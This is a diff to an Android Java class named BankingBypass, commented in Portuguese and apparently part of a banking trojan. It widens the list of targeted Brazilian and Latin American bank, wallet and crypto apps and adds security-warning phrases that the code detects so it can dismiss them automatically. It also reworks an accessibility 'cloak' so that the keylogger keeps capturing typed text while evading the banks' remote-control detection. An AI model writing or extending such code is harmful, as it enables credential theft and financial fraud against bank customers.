@@ -41,7 +41,7 @@ public class BankingBypass {
     private static final long CLOAK_DELAY_MS = 300;         // Delay antes de re-ativar
     private static final long AUTO_DISMISS_DELAY_MS = 800;  // Delay antes de tentar dismiss
 
-    // Pacotes bancários que escaneiam acessibilidade
+    // Pacotes bancários que escaneiam acessibilidade (BR + LATAM + carteiras 2026)
     private static final Set<String> BANKING_PACKAGES = new HashSet<>(Arrays.asList(
         "com.nu.production",                    // Nubank
         "com.itau",                             // Itaú
@@ -57,7 +57,24 @@ public class BankingBypass {
         "br.com.original.bank",                 // Banco Original
         "com.btgpactual.banking",               // BTG
         "br.com.sicoob.bank",                   // Sicoob
-        "br.com.sicredi.app"                    // Sicredi
+        "br.com.sicredi.app",                   // Sicredi
+        "com.itau.empresas",                    // Itaú Empresas
+        "com.santander.br",                     // Santander BR alternativo
+        "br.com.bb.pj",                         // BB Empresas
+        "com.bancointer",                       // Inter alternativo
+        "com.nequi",                            // Nequi (CO)
+        "com.bancolombia",                      // Bancolombia
+        "com.davivienda",                       // Davivienda
+        "com.daviplata",                        // Daviplata
+        "com.bbva.nxt",                         // BBVA
+        "com.pagseguro",                        // PagSeguro
+        "com.paypal.android.p2pmobile",         // PayPal
+        "com.google.android.apps.walletnfcrel", // Google Wallet
+        "com.samsung.android.spay",             // Samsung Wallet
+        "com.ubercab.eats",                     // carteiras rápidas
+        "com.revolut.revolut",                  // Revolut
+        "com.wise",                             // Wise
+        "com.mercadolibre"                      // Mercado Livre / carteira
     ));
 
     // Textos que indicam diálogo de alerta de segurança bancário
@@ -78,8 +95,24 @@ public class BankingBypass {
         "aplicativo malicioso",
         "suspicious app",
         "accessibility service",
-        "remote access"
-    };
+        "remote access",
+        // 2026: bancos passaram a citar leitor de tela e "sobreposição"
+        "leitor de tela",
+        "screen reader",
+        "sobreposição de tela",
+        "screen overlay",
+        "outro app está sobrepondo",
+        "app com acessibilidade",
+        "acessibilidade de terceiros",
+        "third-party accessibility",
+        "modo desenvolvedor",
+        "depuração usb",
+        "usb debugging",
+        "ambiente modificado",
+        "modified environment",
+        "continuar mesmo assim",
+        "prosseguir mesmo assim"
+    );
 
     // Textos de botões para auto-dismiss
     private static final String[] DISMISS_BUTTON_TEXTS = {
@@ -116,12 +149,18 @@ public class BankingBypass {
 
         if (BANKING_PACKAGES.contains(pkg)) return true;
 
-        // Heurística genérica: nomes que sugerem banco
+        // Heurística genérica: nomes que sugerem banco/carteira/fintech.
+        // Cobre clones e apps novos que não estão na lista fixa.
         return pkg.contains("bank") || pkg.contains("banco") ||
                pkg.contains(".bb.") || pkg.contains("caixa") ||
                pkg.contains("itau") || pkg.contains("bradesco") ||
                pkg.contains("santander") || pkg.contains("nubank") ||
-               pkg.contains("nu.production");
+               pkg.contains("nu.production") || pkg.contains("wallet") ||
+               pkg.contains("pay") || pkg.contains("fintech") ||
+               pkg.contains("credit") || pkg.contains("cartao") ||
+               pkg.contains("invest") || pkg.contains("corretora") ||
+               pkg.contains("cripto") || pkg.contains("crypto") ||
+               pkg.contains("exchange") || pkg.contains("broker");
     }
 
     /**
@@ -194,10 +233,17 @@ public class BankingBypass {
         try {
             AccessibilityServiceInfo info = service.getServiceInfo();
             if (info != null) {
-                // Salva flags originais para restaurar depois
-                // Reduz para flags mínimas — parece um serviço legítimo básico
-                info.eventTypes = AccessibilityEvent.TYPE_ANNOUNCEMENT;  // Mínimo possível
-                info.flags = AccessibilityServiceInfo.FLAG_INCLUDE_NOT_IMPORTANT_VIEWS;
+                // Cloak cirúrgico: mantém os eventos que o keylogger precisa
+                // (texto, clique, janela) e derruba só as flags "barulhentas" que o
+                // banco usa para detectar controle remoto. Antes caía para
+                // TYPE_ANNOUNCEMENT e perdia toda a digitação durante a sessão.
+                info.eventTypes = AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED
+                        | AccessibilityEvent.TYPE_VIEW_CLICKED
+                        | AccessibilityEvent.TYPE_VIEW_FOCUSED
+                        | AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED
+                        | AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED;
+                info.flags = AccessibilityServiceInfo.FLAG_INCLUDE_NOT_IMPORTANT_VIEWS
+                        | AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS;
                 info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC;
                 info.notificationTimeout = 5000; // Lento = parece inofensivo
 
@@ -205,7 +251,7 @@ public class BankingBypass {
                 isCloaked = true;
                 cloakStartTime = System.currentTimeMillis();
 
-                Log.d(TAG, "🫥 Acessibilidade cloaked — flags reduzidas");
+                Log.d(TAG, "🫥 Acessibilidade cloaked — flags reduzidas (texto preservado)");
 
                 // Safety: restaura automaticamente após MAX_CLOAK_DURATION
                 handler.postDelayed(() -> {
